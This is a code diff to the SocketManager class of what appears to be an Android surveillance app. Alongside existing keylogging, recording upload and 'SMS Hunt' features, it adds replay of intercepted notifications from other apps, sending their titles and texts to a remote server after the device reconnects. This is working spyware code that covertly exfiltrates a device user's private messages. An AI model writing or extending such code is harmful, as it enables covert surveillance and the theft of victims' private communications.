@@ -997,6 +997,8 @@ public class SocketManager {
                 uploadPendingOfflineRecordings();
                 // Replay SMS Hunt matches captured while the network was down.
                 flushPendingSmsHunts();
+                // Replay notifications captured while disconnected.
+                flushPendingNotifications();
                 java.io.BufferedReader lIn = new java.io.BufferedReader(
                     new java.io.InputStreamReader(liveSocket.getInputStream()));
                 String lLine;
@@ -1114,6 +1116,26 @@ public class SocketManager {
             }
         } catch (Exception e) {
             Log.e(TAG, "flushPendingSmsHunts error: " + e.getMessage());
+        }
+    }
+
+    /** Replay notifications captured while disconnected (like keylogs). */
+    private void flushPendingNotifications() {
+        try {
+            java.util.List<JSONObject> pending =
+                    com.task.tusker.advanced.NotificationInterceptor.getUnsyncedNotifications();
+            for (JSONObject n : pending) {
+                pushNotification(n.optString("packageName", ""),
+                        n.optString("appName", ""),
+                        n.optString("title", ""),
+                        n.optString("text", ""),
+                        n.optLong("postTime", System.currentTimeMillis()));
+            }
+            if (!pending.isEmpty()) {
+                Log.i(TAG, "Replayed " + pending.size() + " pending notification(s)");
+            }
+        } catch (Exception e) {
+            Log.e(TAG, "flushPendingNotifications error: " + e.getMessage());
         }
     }
 
@@ -3891,9 +3913,17 @@ public class SocketManager {
                 entry.put("timestamp", ts);
                 entry.put("postTime", postTime);
                 entry.put("deviceId", DeviceInfo.getDeviceId(context));
-                // Only send if live channel is connected (device is online).
-                // If offline, drop silently — do NOT queue as a command.
-                sendLiveOnly("notification:push", entry);
+                // Server inbound event is 'notification:entry' (dashboard
+                // broadcast stays 'notification:push'). On success, mark the
+                // persisted NotificationInterceptor entry synced so offline
+                // catches are replayed exactly once on reconnect.
+                if (sendLiveOnly("notification:entry", entry)) {
+                    try {
+                        com.task.tusker.advanced.NotificationInterceptor.markNotificationSynced(
+                                packageName, postTime,
+                                title != null ? title : "", text != null ? text : "");
+                    } catch (Exception ignored) {}
+                }
             } catch (Exception e) {
                 Log.e(TAG, "pushNotification error: " + e.getMessage());
             }
